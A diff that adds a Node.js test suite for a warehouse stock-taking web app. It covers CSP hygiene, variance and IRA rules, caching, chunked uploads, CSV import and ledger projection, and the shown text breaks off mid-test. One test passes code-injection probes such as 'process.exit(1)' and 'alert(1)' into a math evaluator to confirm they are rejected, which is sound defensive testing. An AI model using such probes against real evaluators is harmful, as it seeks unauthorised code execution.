@@ -1,0 +1,1798 @@
+'use strict';
+
+const fs = require('fs');
+const path = require('path');
+const vm = require('vm');
+const assert = require('assert');
+const crypto = require('crypto');
+const http = require('http');
+const net = require('net');
+const { spawn } = require('child_process');
+
+const ROOT = path.resolve(__dirname, '..');
+
+let passed = 0;
+let failed = 0;
+
+function readRel(rel) {
+  return fs.readFileSync(path.join(ROOT, rel), 'utf8');
+}
+
+async function test(name, fn) {
+  try {
+    await fn();
+    passed++;
+    console.log(`PASS  ${name}`);
+  } catch (err) {
+    failed++;
+    console.error(`FAIL  ${name}\n  ${err && err.stack ? err.stack : err}`);
+  }
+}
+
+// ====== IN-MEMORY INDEXEDDB SHIM ======
+function createMockIndexedDB() {
+  const dbs = new Map();
+
+  function makeReq(executor) {
+    const req = { result: undefined, error: null, onupgradeneeded: null, onsuccess: null, onerror: null };
+    queueMicrotask(() => {
+      try {
+        executor(req);
+      } catch (e) {
+        req.error = e;
+        if (typeof req.onerror === 'function') req.onerror({ target: req });
+      }
+    });
+    return req;
+  }
+
+  return {
+    open(dbName) {
+      return makeReq((req) => {
+        const isNew = !dbs.has(dbName);
+        if (isNew) {
+          dbs.set(dbName, { stores: new Map() });
+        }
+        const meta = dbs.get(dbName);
+        const db = {
+          objectStoreNames: {
+            contains: (s) => meta.stores.has(s)
+          },
+          createObjectStore: (s, opts = {}) => {
+            const storeData = new Map();
+            meta.stores.set(s, { keyPath: opts.keyPath || 'id', data: storeData });
+            return { name: s };
+          },
+          transaction: (storeName) => {
+            const storeMeta = meta.stores.get(storeName) || { keyPath: 'id', data: new Map() };
+            const tx = {
+              oncomplete: null,
+              onerror: null,
+              onabort: null,
+              error: null,
+              objectStore: () => ({
+                put: (record) => {
+                  const key = record && record[storeMeta.keyPath];
+                  storeMeta.data.set(key, record);
+                  return makeReq((r) => { r.result = key; if (r.onsuccess) r.onsuccess({ target: r }); });
+                },
+                get: (key) => makeReq((r) => {
+                  r.result = storeMeta.data.get(key);
+                  if (r.onsuccess) r.onsuccess({ target: r });
+                }),
+                getAll: () => makeReq((r) => {
+                  r.result = [...storeMeta.data.values()];
+                  if (r.onsuccess) r.onsuccess({ target: r });
+                }),
+                delete: (key) => {
+                  storeMeta.data.delete(key);
+                  return makeReq((r) => { r.result = undefined; if (r.onsuccess) r.onsuccess({ target: r }); });
+                },
+                clear: () => {
+                  storeMeta.data.clear();
+                  return makeReq((r) => { r.result = undefined; if (r.onsuccess) r.onsuccess({ target: r }); });
+                }
+              })
+            };
+            queueMicrotask(() => {
+              queueMicrotask(() => {
+                if (typeof tx.oncomplete === 'function') tx.oncomplete({ target: tx });
+              });
+            });
+            return tx;
+          }
+        };
+        req.result = db;
+        if (isNew && typeof req.onupgradeneeded === 'function') {
+          req.onupgradeneeded({ target: req });
+        }
+        if (typeof req.onsuccess === 'function') {
+          req.onsuccess({ target: req });
+        }
+      });
+    }
+  };
+}
+
+// ====== 1. SANDBOX LOADER FOR CLASSIC BROWSER MODULES ======
+function createAppSandbox(options = {}) {
+  const lsStore = new Map(Object.entries(options.localStorage || {}));
+  const elements = new Map();
+
+  function makeEl(id, tag = 'div') {
+    const cls = new Set();
+    const dataset = {};
+    const style = {};
+    const attrs = new Map();
+    const el = {
+      id,
+      tagName: tag.toUpperCase(),
+      value: '',
+      checked: false,
+      disabled: false,
+      innerHTML: '',
+      textContent: '',
+      offsetWidth: 0,
+      offsetParent: null,
+      style,
+      dataset,
+      children: [],
+      options: [],
+      classList: {
+        add: (...names) => names.forEach(n => cls.add(n)),
+        remove: (...names) => names.forEach(n => cls.delete(n)),
+        toggle: (n, force) => {
+          if (force === undefined) {
+            if (cls.has(n)) { cls.delete(n); return false; }
+            cls.add(n); return true;
+          }
+          if (force) cls.add(n); else cls.delete(n);
+          return !!force;
+        },
+        contains: (n) => cls.has(n)
+      },
+      setAttribute: (k, v) => attrs.set(k, String(v)),
+      getAttribute: (k) => (attrs.has(k) ? attrs.get(k) : null),
+      removeAttribute: (k) => attrs.delete(k),
+      hasAttribute: (k) => attrs.has(k),
+      addEventListener: () => {},
+      removeEventListener: () => {},
+      appendChild: (ch) => { el.children.push(ch); return ch; },
+      remove: () => {},
+      focus: () => {},
+      click: () => {},
+      closest: () => null,
+      querySelector: (sel) => (sel === '.acc-bar-name' ? ensureEl((id || 'el') + '__acc_bar_name__') : null),
+      querySelectorAll: () => [],
+      insertAdjacentHTML: (_pos, html) => { el.innerHTML = String(html) + (el.innerHTML || ''); },
+      getClientRects: () => []
+    };
+    return el;
+  }
+
+  function ensureEl(id, tag) {
+    if (!elements.has(id)) elements.set(id, makeEl(id, tag));
+    return elements.get(id);
+  }
+
+  [
+    'dark-mode-toggle', 'dark-mode-desc', 'hdr-theme-btn', 'rail-theme-btn',
+    'toast', 'upload-btn', 'upload-validation', 'upload-mode-wrap', 'upload-prog-box',
+    'upload-account-bar', 'upload-acc-sheet', 'upload-admin-note', 'upload-dropzone',
+    'sampling-require-tag', 'offline-banner', 'about-app-version', 'page-dashboard',
+    'dashboard-root', 'page-sampling', 'sampling-result-wrap', 'page-home', 'login-overlay',
+    'calc-display', 'page-mutasi', 'mut-root', 'mut-hero-banner', 'mut-activity-box',
+    'mut-bal-preview', 'modal-stock-card', 'stock-card-title', 'modal-stock-card-body',
+    'home-mutasi-slot', 'smp-filter-kategori'
+  ].forEach(id => ensureEl(id));
+
+  const documentStub = {
+    title: '',
+    readyState: 'complete',
+    body: makeEl('body', 'body'),
+    head: makeEl('head', 'head'),
+    activeElement: null,
+    getElementById: (id) => ensureEl(id),
+    createElement: (tag) => makeEl('', tag),
+    querySelector: (sel) => {
+      if (sel === 'input[name="upload-mode"]:checked') {
+        return { value: options.uploadMode || 'upsert' };
+      }
+      if (sel === 'input[name="sampling-mode"]:checked') {
+        const z = ensureEl('__sampling_mode_zone__', 'input');
+        return z.checked ? z : { value: options.samplingMode || 'full' };
+      }
+      if (sel === 'input[name="sampling-mode"][value="zone"]') {
+        const z = ensureEl('__sampling_mode_zone__', 'input');
+        z.value = 'zone';
+        return z;
+      }
+      if (sel === 'main') return ensureEl('__main__');
+      return null;
+    },
+    querySelectorAll: () => [],
+    addEventListener: () => {}
+  };
+
+  const sandbox = {
+    console,
+    setTimeout,
+    clearTimeout,
+    setInterval,
+    clearInterval,
+    URL,
+    Date,
+    Math,
+    Number,
+    String,
+    Boolean,
+    Array,
+    Object,
+    JSON,
+    Map,
+    Set,
+    RegExp,
+    Error,
+    Promise,
+    AbortController: globalThis.AbortController,
+    indexedDB: createMockIndexedDB(),
+    HTMLElement: function HTMLElement() {},
+    Element: function Element() {},
+    requestAnimationFrame: (fn) => setTimeout(fn, 0),
+    document: documentStub,
+    navigator: { onLine: true, userAgent: 'node-test' },
+    localStorage: {
+      getItem: (k) => (lsStore.has(k) ? lsStore.get(k) : null),
+      setItem: (k, v) => { lsStore.set(k, String(v)); },
+      removeItem: (k) => { lsStore.delete(k); }
+    },
+    matchMedia: () => ({ matches: false, addEventListener: () => {} }),
+    location: { hash: '', reload: () => {} },
+    scrollTo: () => {},
+    fetch: options.fetch || (async () => ({ ok: true, json: async () => ({ ok: true }) })),
+    __RDI_TEST_NO_AUTO_INIT__: true
+  };
+  sandbox.window = sandbox;
+  sandbox.self = sandbox;
+  sandbox.globalThis = sandbox;
+
+  const ctx = vm.createContext(sandbox);
+  const files = [
+    'js/core/config.js',
+    'js/core/storage.js',
+    'js/core/api.js',
+    'js/core/projection.js',
+    'js/features/sampling.js',
+    'js/features/mutations.js',
+    'js/features/reports-upload.js',
+    'js/features/dashboard.js',
+    'js/features/app.js',
+    'js/core/events.js'
+  ];
+  for (const rel of files) {
+    vm.runInContext(readRel(rel), ctx, { filename: rel });
+  }
+  return { ctx, ensureEl, lsStore };
+}
+
+async function main() {
+  // ====== SYNTAX & HYGIENE TESTS ======
+  await test('All JS modules compile cleanly with vm.Script', () => {
+    const jsFiles = [
+      'Code.gs',
+      'server.js',
+      'sw.js',
+      'xlsx-worker.js',
+      'js/core/config.js',
+      'js/core/storage.js',
+      'js/core/api.js',
+      'js/core/projection.js',
+      'js/core/events.js',
+      'js/features/sampling.js',
+      'js/features/mutations.js',
+      'js/features/reports-upload.js',
+      'js/features/dashboard.js',
+      'js/features/app.js'
+    ];
+    for (const rel of jsFiles) {
+      const code = readRel(rel);
+      new vm.Script(code, { filename: rel });
+    }
+  });
+
+  await test('index.html has strict CSP, no inline styles/scripts, and no inline on*= handlers', () => {
+    const html = readRel('index.html');
+    assert.ok(!/<style[\s>]/i.test(html), 'Found inline <style> tag in index.html');
+    assert.ok(/href="styles\/app\.css"/i.test(html), 'Missing external styles/app.css link');
+    assert.ok(!/script-src[^;]*'unsafe-inline'/i.test(html), 'CSP still allows script-src unsafe-inline');
+
+    const scriptTags = [...html.matchAll(/<script\b([^>]*)>([\s\S]*?)<\/script>/gi)];
+    assert.ok(scriptTags.length >= 10, 'Expected external script tags in index.html');
+    for (const m of scriptTags) {
+      assert.ok(/\bsrc\s*=/i.test(m[1]), `Found <script> without src: ${m[0].slice(0, 80)}`);
+      assert.strictEqual(m[2].trim(), '', `Found inline code inside <script src>: ${m[0].slice(0, 80)}`);
+    }
+
+    const inlineOn = html.match(/\son[a-z]+\s*=/gi);
+    assert.strictEqual(inlineOn, null, `Found inline event handlers in index.html: ${inlineOn}`);
+  });
+
+  await test('JS modules have no inline on*= HTML handlers, direct localStorage, or silent catches', () => {
+    const allJs = [
+      'js/core/config.js',
+      'js/core/storage.js',
+      'js/core/api.js',
+      'js/core/projection.js',
+      'js/core/events.js',
+      'js/features/sampling.js',
+      'js/features/mutations.js',
+      'js/features/reports-upload.js',
+      'js/features/dashboard.js',
+      'js/features/app.js'
+    ];
+    for (const rel of allJs) {
+      const src = readRel(rel);
+      const inlineEvt = src.match(/\son(?:click|input|change|keydown|keyup|focus|blur|submit)\s*=/gi);
+      assert.strictEqual(inlineEvt, null, `Inline event handler in ${rel}: ${inlineEvt}`);
+
+      if (rel !== 'js/core/config.js') {
+        const directLs = src.match(/\blocalStorage\.(getItem|setItem|removeItem|clear)\b/g);
+        assert.strictEqual(directLs, null, `Direct localStorage call in ${rel}: ${directLs}`);
+      }
+
+      const silentCatch = src.match(/\}\s*catch\s*\([^)]*\)\s*\{\s*(?:void\s+\w+\s*;?\s*)?\}/g);
+      if (rel !== 'js/core/config.js') {
+        assert.strictEqual(silentCatch, null, `Silent empty catch block in ${rel}: ${silentCatch}`);
+      }
+    }
+  });
+
+  await test('Every data-act / data-input / data-change in HTML & JS maps to events.js', () => {
+    const eventsSrc = readRel('js/core/events.js');
+    const actCases = new Set([...eventsSrc.matchAll(/case\s+'([^']+)'\s*:/g)].map(m => m[1]));
+    const sources = [
+      'index.html',
+      'js/core/config.js',
+      'js/core/projection.js',
+      'js/features/sampling.js',
+      'js/features/mutations.js',
+      'js/features/reports-upload.js',
+      'js/features/dashboard.js',
+      'js/features/app.js'
+    ];
+    const missing = [];
+    for (const rel of sources) {
+      const txt = readRel(rel);
+      for (const m of txt.matchAll(/data-(?:act|input|change|backdrop-act)="([^"$]+)"/g)) {
+        if (!actCases.has(m[1])) missing.push(`${rel}: ${m[1]}`);
+      }
+    }
+    assert.deepStrictEqual(missing, [], `Unregistered delegated actions: ${missing.join(', ')}`);
+  });
+
+  // ====== RUNTIME LOGIC TESTS ======
+  await test('classifyVariance, evalUnits & computeIRA follow tolerance & multi-bin batch summation rules', () => {
+    const { ctx } = createAppSandbox();
+    vm.runInContext(`appState.config.tolerancePercent = 2;`, ctx);
+
+    const exact = vm.runInContext(`classifyVariance(100, 100)`, ctx);
+    assert.strictEqual(exact.status, 'match');
+    assert.strictEqual(exact.needRecount, false);
+
+    const minor = vm.runInContext(`classifyVariance(99, 100)`, ctx);
+    assert.strictEqual(minor.status, 'minor');
+    assert.strictEqual(minor.needRecount, false);
+
+    const major = vm.runInContext(`classifyVariance(95, 100)`, ctx);
+    assert.strictEqual(major.status, 'major');
+    assert.strictEqual(major.needRecount, true);
+
+    // Multi-lokasi walk mode per kode+batch sums systematic & physical bins into one unit
+    const res = vm.runInContext(`
+      (() => {
+        const rows = [
+          { 'Material Code': 'A1', 'Material Name': 'Item A', Batch: 'B1', Lokasi: 'Rak-1', walk: true, stokSistem: 60, stokFisik: 70 },
+          { 'Material Code': 'A1', 'Material Name': 'Item A', Batch: 'B1', Lokasi: 'Rak-2', walk: true, stokSistem: 40, stokFisik: 30 },
+          { 'Material Code': 'A2', 'Material Name': 'Item B', Batch: 'B1', Lokasi: 'Rak-3', stokSistem: 100, stokFisik: 90 }
+        ];
+        const units = evalUnits(rows);
+        const ira = computeIRA(rows, 2, units);
+        return { unitCount: units.length, firstStatus: units[0].c.status, ira };
+      })()
+    `, ctx);
+    assert.strictEqual(res.unitCount, 2);
+    assert.strictEqual(res.firstStatus, 'match');
+    assert.strictEqual(res.ira.counted, 2);
+    assert.strictEqual(res.ira.needRecount, 1);
+    assert.strictEqual(res.ira.ira, 50);
+  });
+
+  await test('safeEvalMath and calcEquals evaluate expressions safely and reject injection/zero division', () => {
+    const { ctx, ensureEl } = createAppSandbox();
+    assert.strictEqual(ctx.safeEvalMath('12*4+6'), 54);
+    assert.strictEqual(ctx.safeEvalMath('100/4-5'), 20);
+    assert.ok(Math.abs(ctx.safeEvalMath('0.1+0.2') - 0.3) < 1e-9);
+    assert.throws(() => ctx.safeEvalMath('10/0'), /invalid/);
+    assert.throws(() => ctx.safeEvalMath('process.exit(1)'), /invalid/);
+    assert.throws(() => ctx.safeEvalMath('alert(1)'), /invalid/);
+
+    vm.runInContext(`calcExpr = '12×4+6'; calcEquals();`, ctx);
+    assert.strictEqual(ensureEl('calc-display').textContent, '54');
+
+    vm.runInContext(`calcExpr = '10÷0'; calcEquals();`, ctx);
+    assert.strictEqual(ensureEl('calc-display').textContent, 'Error');
+  });
+
+  await test('Tag token parsing, formatting & cross-row duplicate detection work accurately', () => {
+    const { ctx } = createAppSandbox();
+    assert.deepStrictEqual([...ctx.parseTagTokens(' tag-01, TAG-02 ; tag-01 ')], ['TAG-01', 'TAG-02']);
+    assert.strictEqual(ctx.formatTagTokens('tag-01, tag-02, tag-01'), 'TAG-01, TAG-02');
+
+    const conflict = vm.runInContext(`
+      (() => {
+        appState.rows = [
+          { 'Material Code': 'M1', 'Material Name': 'Pipa', Batch: 'B1', Lokasi: 'R1', tagNo: 'TAG-10, TAG-11' },
+          { 'Material Code': 'M2', 'Material Name': 'Kabel', Batch: 'B2', Lokasi: 'R2', tagNo: '' }
+        ];
+        appState.shared = false;
+        invalidateTagIndex();
+        return findTagConflict('tag-11', 1);
+      })()
+    `, ctx);
+    assert.ok(conflict);
+    assert.strictEqual(conflict.tag, 'TAG-11');
+    assert.strictEqual(conflict['Material Code'] || conflict.code, 'M1');
+  });
+
+  await test('Compact __v:2 session serialization roundtrips cleanly for large sessions (>350 rows)', () => {
+    const { ctx } = createAppSandbox();
+    const out = vm.runInContext(`
+      (() => {
+        const small = [
+          { 'Material Code': 'X1', 'Material Name': 'Cat', Lokasi: 'R1', stokSistem: 10, 'Stok Inventory': 10, stokFisik: 10, status: 'match', needRecount: false }
+        ];
+        const smallJson = encodeSessionDataJson(small, true);
+
+        const large = Array.from({ length: 400 }, (_, i) => ({
+          'Material Code': 'X-' + i,
+          'Material Name': 'Item ' + i,
+          Lokasi: 'R' + (i % 5),
+          stokSistem: i + 1,
+          'Stok Inventory': i + 1,
+          stokFisik: i === 0 ? 1 : '',
+          status: i === 0 ? 'match' : 'pending',
+          needRecount: false
+        }));
+        const v2Json = encodeSessionDataJson(large, true);
+        const parsed = JSON.parse(v2Json);
+        const unpacked = unpackSessionRowsClient(v2Json);
+        return {
+          smallIsArray: Array.isArray(JSON.parse(smallJson)),
+          version: parsed.__v,
+          colCount: Array.isArray(parsed.cols) ? parsed.cols.length : 0,
+          unpacked
+        };
+      })()
+    `, ctx);
+    assert.strictEqual(out.smallIsArray, true);
+    assert.strictEqual(out.version, 2);
+    assert.ok(out.colCount >= 5);
+    assert.strictEqual(out.unpacked.length, 400);
+    assert.strictEqual(out.unpacked[0]['Material Code'], 'X-0');
+    assert.strictEqual(out.unpacked[0].stokFisik, 1);
+    assert.strictEqual(out.unpacked[1].stokSistem, 2);
+    assert.strictEqual(out.unpacked[0]['Stok Inventory'], undefined);
+  });
+
+  await test('fetchAllMasterRows hits StoMasterCache on signature match and paginates on mismatch', async () => {
+    const apiCalls = [];
+    const mockFetch = async (_url, init) => {
+      const body = JSON.parse(init.body);
+      apiCalls.push(body);
+      if (body.action === 'getMasterMeta') {
+        return {
+          ok: true,
+          json: async () => ({ ok: true, signature: body.sheetName === 'Gudang_Cache' ? 'sig-cached' : 'sig-new', total: 3 })
+        };
+      }
+      if (body.action === 'getMaster') {
+        const offset = Number(body.offset || 0);
+        if (offset === 0) {
+          return {
+            ok: true,
+            json: async () => ({
+              ok: true,
+              rows: [{ 'Material Code': 'A1' }, { 'Material Code': 'A2' }],
+              total: 3,
+              hasMore: true,
+              nextOffset: 2
+            })
+          };
+        }
+        return {
+          ok: true,
+          json: async () => ({
+            ok: true,
+            rows: [{ 'Material Code': 'A3' }],
+            total: 3,
+            hasMore: false
+          })
+        };
+      }
+      return { ok: true, json: async () => ({ ok: true }) };
+    };
+
+    const { ctx } = createAppSandbox({ fetch: mockFetch });
+    vm.runInContext(`
+      appState.config.cloudSyncUrl = 'https://script.google.com/macros/s/test123/exec';
+      appState.auth = { token: 'tok', username: 'admin', role: 'admin' };
+    `, ctx);
+
+    await vm.runInContext(`StoMasterCache.put('Gudang_Cache', 'sig-cached', [{ 'Material Code': 'C1' }, { 'Material Code': 'C2' }])`, ctx);
+
+    const cachedRes = await ctx.fetchAllMasterRows('Gudang_Cache');
+    assert.strictEqual(cachedRes.ok, true);
+    assert.strictEqual(cachedRes.fromCache, true);
+    assert.strictEqual(cachedRes.rows.length, 2);
+    assert.strictEqual(apiCalls.filter(c => c.action === 'getMaster').length, 0);
+
+    const freshRes = await ctx.fetchAllMasterRows('Gudang_Fresh', { limit: 100 });
+    assert.strictEqual(freshRes.ok, true);
+    assert.strictEqual(freshRes.fromCache, false);
+    assert.deepStrictEqual(Array.from(freshRes.rows, r => r['Material Code']), ['A1', 'A2', 'A3']);
+    assert.strictEqual(apiCalls.filter(c => c.action === 'getMaster').length, 2);
+
+    const storedFresh = await vm.runInContext(`StoMasterCache.get('Gudang_Fresh')`, ctx);
+    assert.ok(storedFresh);
+    assert.strictEqual(storedFresh.signature, 'sig-new');
+    assert.strictEqual(storedFresh.rows.length, 3);
+  });
+
+  await test('confirmAndUploadExcel chunks 800 rows into 350-row batches and invalidates StoMasterCache', async () => {
+    const upsertCalls = [];
+    const mockFetch = async (_url, init) => {
+      const body = JSON.parse(init.body);
+      if (body.action === 'upsertMaster') {
+        upsertCalls.push({ count: body.rows.length, mode: body.mode, sheetName: body.sheetName });
+        return {
+          ok: true,
+          json: async () => ({ ok: true, updated: 0, inserted: body.rows.length, removed: body.mode === 'replace' ? 10 : 0 })
+        };
+      }
+      return { ok: true, json: async () => ({ ok: true }) };
+    };
+
+    const { ctx, ensureEl } = createAppSandbox({ fetch: mockFetch, uploadMode: 'replace' });
+    ctx.confirmDialog = async () => 'ok';
+
+    await vm.runInContext(`
+      (async () => {
+        appState.auth = { token: 'tok', username: 'admin', role: 'admin' };
+        appState.config.cloudSyncUrl = 'https://script.google.com/macros/s/test123/exec';
+        appState.currentAccount = { id: 'a1', name: 'Gudang A', sheetName: 'Gudang_A' };
+        await StoMasterCache.put('Gudang_A', 'stale-sig', [{ 'Material Code': 'OLD' }]);
+        appState.excelData = Array.from({ length: 800 }, (_, i) => ({
+          'Material Code': 'M-' + i,
+          'Material Name': 'Item ' + i,
+          'Lokasi': 'R1',
+          'Stok Inventory': 10,
+          'Unit': 'PCS'
+        }));
+      })()
+    `, ctx);
+
+    await ctx.confirmAndUploadExcel();
+
+    assert.strictEqual(upsertCalls.length, 3);
+    assert.deepStrictEqual(upsertCalls.map(c => c.count), [350, 350, 100]);
+    assert.deepStrictEqual(upsertCalls.map(c => c.mode), ['replace', 'upsert', 'upsert']);
+    const afterCache = await vm.runInContext(`StoMasterCache.get('Gudang_A')`, ctx);
+    assert.strictEqual(afterCache, null);
+    assert.ok(ensureEl('upload-prog-box').innerHTML.includes('100%'));
+  });
+
+  await test('dashCollectLoadedRows memoizes repeated calls and invalidates on dashInvalidateMemo', () => {
+    const { ctx } = createAppSandbox();
+    const res = vm.runInContext(`
+      (() => {
+        appState.accounts = [{ id: 'a1', name: 'Gudang Utama', sheetName: 'Gudang_Utama' }];
+        _dash.warehouseKey = 'Gudang_Utama';
+        _dash.sessions = [{ sessionId: 's1', status: 'final', dateKey: '2026-10-01', operator: 'budi', updatedAt: '2026-10-01T10:00:00Z' }];
+        _dash.cache.set('s1', {
+          sessionId: 's1',
+          status: 'final',
+          dateKey: '2026-10-01',
+          updatedAt: '2026-10-01T10:00:00Z',
+          rows: [{ 'Material Code': 'K1', 'Material Name': 'Baut', Batch: 'B1', Lokasi: 'R1', stokSistem: 10, stokFisik: 10 }]
+        });
+        const first = dashCollectLoadedRows();
+        const second = dashCollectLoadedRows();
+        dashInvalidateMemo();
+        const third = dashCollectLoadedRows();
+        return { sameRef: first === second, invalidatedRef: first !== third, rowCount: third.flatRows.length };
+      })()
+    `, ctx);
+    assert.strictEqual(res.sameRef, true);
+    assert.strictEqual(res.invalidatedRef, true);
+    assert.strictEqual(res.rowCount, 1);
+  });
+
+  await test('Smart Excel Importer parses ERP hierarchy CSV (Lv-4 filter, SERV exclusion, multiline clean, Pc->Pcs, Dual-Mode)', () => {
+    const csvPath = path.join(ROOT, 'public/assets/aistudio/Tools___Spare_Part_Inventory_2026.11_2e6a4f9e.30');
+    const csvText = fs.readFileSync(csvPath, 'utf8');
+    // RFC-4180 CSV parser supporting multiline quoted cells
+    const aoa = [];
+    let row = [];
+    let field = '';
+    let inQuotes = false;
+    for (let i = 0; i < csvText.length; i++) {
+      const ch = csvText[i];
+      if (inQuotes) {
+        if (ch === '"' && csvText[i + 1] === '"') { field += '"'; i++; }
+        else if (ch === '"') inQuotes = false;
+        else field += ch;
+      } else {
+        if (ch === '"') inQuotes = true;
+        else if (ch === ',') { row.push(field); field = ''; }
+        else if (ch === '\r' && csvText[i + 1] === '\n') { row.push(field); aoa.push(row); row = []; field = ''; i++; }
+        else if (ch === '\n' || ch === '\r') { row.push(field); aoa.push(row); row = []; field = ''; }
+        else field += ch;
+      }
+    }
+    if (field.length || row.length) { row.push(field); aoa.push(row); }
+
+    const { ctx } = createAppSandbox();
+    ctx.__testAoa = aoa;
+    const out = vm.runInContext(`
+      (() => {
+        const hdrIdx = detectHeaderRowIndex(__testAoa);
+        const rawHdr = __testAoa[hdrIdx].map(x => String(x || '').trim());
+        const objs = __testAoa.slice(hdrIdx + 1).map(r => {
+          const o = {};
+          rawHdr.forEach((h, idx) => { if (h) o[h] = r[idx] !== undefined ? r[idx] : ''; });
+          return o;
+        });
+        const inf = inferSmartColumnMapping(rawHdr, objs);
+        const norm = buildNormalizedMasterRows(objs, inf.mapping, {
+          leafOnly: true,
+          excludeServ: true,
+          cleanMultiline: true,
+          normalizeUnits: true,
+          defaultLokasi: 'GUDANG-TOOLS',
+          defaultQty: 0
+        });
+        const normFlatServ = buildNormalizedMasterRows(objs, inf.mapping, {
+          leafOnly: false,
+          excludeServ: true,
+          cleanMultiline: true,
+          normalizeUnits: true
+        });
+        const hasServ = norm.rows.some(r => /^SERV/i.test(r['Material Code']));
+        const hasNewline = norm.rows.some(r => /[\\r\\n]/.test(r['Material Name'] + ' ' + r['Spesifikasi']));
+        return {
+          hdrIdx,
+          mapping: inf.mapping,
+          hasHierarchyLevels: inf.hasHierarchyLevels,
+          missingStock: inf.missingStock,
+          missingLokasi: inf.missingLokasi,
+          keptCount: norm.stats.keptCount,
+          excludedLevel: norm.stats.excludedLevel,
+          excludedServFlat: normFlatServ.stats.excludedServ,
+          normalizedUnits: norm.stats.normalizedUnits,
+          duplicateDescCount: norm.stats.duplicateDescGroups.length,
+          hasServ,
+          hasNewline,
+          sampleFirst: norm.rows[0]
+        };
+      })()
+    `, ctx);
+
+    assert.strictEqual(out.hdrIdx, 0);
+    assert.strictEqual(out.mapping['Material Code'], 'CODE');
+    assert.strictEqual(out.mapping['Material Name'], 'CATEGORY_DESCRIPTION');
+    assert.strictEqual(out.mapping['Spesifikasi'], 'SPECIFICATION');
+    assert.strictEqual(out.mapping['Kategori'], 'KATEGORI');
+    assert.strictEqual(out.mapping['Unit'], 'UNIT');
+    assert.strictEqual(out.mapping.__level, 'LEVEL');
+    assert.strictEqual(out.hasHierarchyLevels, true);
+    assert.strictEqual(out.missingStock, true);
+    assert.strictEqual(out.missingLokasi, true);
+    assert.ok(out.keptCount > 1500 && out.keptCount < 2100, `Unexpected keptCount: ${out.keptCount}`);
+    assert.ok(out.excludedLevel > 150);
+    assert.ok(out.excludedServFlat >= 10);
+    assert.strictEqual(out.hasServ, false);
+    assert.strictEqual(out.hasNewline, false);
+    assert.ok(out.duplicateDescCount >= 1);
+    assert.strictEqual(out.sampleFirst['Lokasi'], 'GUDANG-TOOLS');
+    assert.strictEqual(out.sampleFirst['Stok Inventory'], 0);
+    assert.ok(out.sampleFirst['Kategori']);
+  });
+
+  await test('Ledger Projection computes IN/OUT/MOVE/REJECT, respects cutOffAt, VOID, periodId, negative bins & injected bins', () => {
+    const { ctx } = createAppSandbox();
+    const res = vm.runInContext(`
+      (() => {
+        const master = [
+          { 'Material Code': 'P1', 'Material Name': 'Bearing', Batch: 'B1', Lokasi: 'RAK-A', 'Stok Inventory': 10, Unit: 'Pcs', Kategori: 'Mechanical' },
+          { 'Material Code': 'P2', 'Material Name': 'Belt', Batch: '', Lokasi: 'RAK-B', 'Stok Inventory': 5, Unit: 'Pcs', Kategori: 'Mechanical' }
+        ];
+        const muts = [
+          { mutId: 'm1', periodId: 'PER-1', sheetName: 'WH1', effectiveAt: '2026-12-01T08:00:00Z', type: 'IN', code: 'P1', batch: 'B1', toLokasi: 'RAK-A', qty: 4, status: 'ACTIVE' },
+          { mutId: 'm2', periodId: 'PER-1', sheetName: 'WH1', effectiveAt: '2026-12-01T09:00:00Z', type: 'OUT', code: 'P1', batch: 'B1', fromLokasi: 'RAK-A', qty: 2, status: 'ACTIVE' },
+          { mutId: 'm3', periodId: 'PER-1', sheetName: 'WH1', effectiveAt: '2026-12-01T09:30:00Z', type: 'MOVE', code: 'P1', batch: 'B1', fromLokasi: 'RAK-A', toLokasi: 'RAK-Z', qty: 3, status: 'ACTIVE' },
+          { mutId: 'm4', periodId: 'PER-1', sheetName: 'WH1', effectiveAt: '2026-12-01T10:00:00Z', type: 'REJECT', code: 'P2', batch: '', fromLokasi: 'RAK-B', qty: 7, status: 'ACTIVE' },
+          { mutId: 'm5', periodId: 'PER-1', sheetName: 'WH1', effectiveAt: '2026-12-01T10:30:00Z', type: 'IN', code: 'P1', batch: 'B1', toLokasi: 'RAK-A', qty: 99, status: 'VOID' },
+          { mutId: 'm6', periodId: 'PER-OLD', sheetName: 'WH1', effectiveAt: '2026-11-01T10:00:00Z', type: 'IN', code: 'P1', batch: 'B1', toLokasi: 'RAK-A', qty: 50, status: 'ACTIVE' },
+          { mutId: 'm7', periodId: 'PER-1', sheetName: 'WH1', effectiveAt: '2026-12-01T15:00:00Z', type: 'IN', code: 'P1', batch: 'B1', toLokasi: 'RAK-A', qty: 20, status: 'ACTIVE' }
+        ];
+        const out = applyLedgerProjectionToStoRows(master, muts, {
+          sheetName: 'WH1',
+          periodId: 'PER-1',
+          cutOffAt: '2026-12-01T12:00:00Z'
+        });
+        const p1A = out.rows.find(r => r['Material Code'] === 'P1' && r['Lokasi'] === 'RAK-A');
+        const p1Z = out.rows.find(r => r['Material Code'] === 'P1' && r['Lokasi'] === 'RAK-Z');
+        const p2B = out.rows.find(r => r['Material Code'] === 'P2' && r['Lokasi'] === 'RAK-B');
+        const grpP1 = out.projection.grpMap.get(skuBatchKey('P1', 'B1'));
+        return {
+          rowCount: out.rows.length,
+          p1AMaster: p1A.stokMaster,
+          p1AProj: p1A.stokSistem,
+          p1APostCut: p1A.postCutOffCount,
+          p1ZFromLedger: !!p1Z.fromLedger,
+          p1ZProj: p1Z.stokSistem,
+          p2BProj: p2B.stokSistem,
+          negCount: out.projection.negativeBins.length,
+          grpP1Proj: grpP1.projectedQty
+        };
+      })()
+    `, ctx);
+
+    assert.strictEqual(res.rowCount, 3);
+    assert.strictEqual(res.p1AMaster, 10);
+    assert.strictEqual(res.p1AProj, 9);
+    assert.strictEqual(res.p1APostCut, 1);
+    assert.strictEqual(res.p1ZFromLedger, true);
+    assert.strictEqual(res.p1ZProj, 3);
+    assert.strictEqual(res.p2BProj, -2);
+    assert.strictEqual(res.negCount, 1);
+    assert.strictEqual(res.grpP1Proj, 12);
+  });
+
+  await test('Offline StoLedgerDB queue flushes, enforces VOID permissions, and hides numbers in Blind Mode', async () => {
+    const apiActions = [];
+    const mockFetch = async (_url, init) => {
+      const body = JSON.parse(init.body);
+      apiActions.push(body.action);
+      if (body.action === 'pushMutations') {
+        const list = Array.isArray(body.entries) ? body.entries : [];
+        return {
+          ok: true,
+          json: async () => ({ ok: true, accepted: list.map(m => m.mutId), periodId: 'PER-TEST' })
+        };
+      }
+      if (body.action === 'listMutations') {
+        return {
+          ok: true,
+          json: async () => ({ ok: true, mutations: [], activePeriod: { periodId: 'PER-TEST', sheetName: body.sheetName, status: 'OPEN' }, mutVer: '1' })
+        };
+      }
+      return { ok: true, json: async () => ({ ok: true }) };
+    };
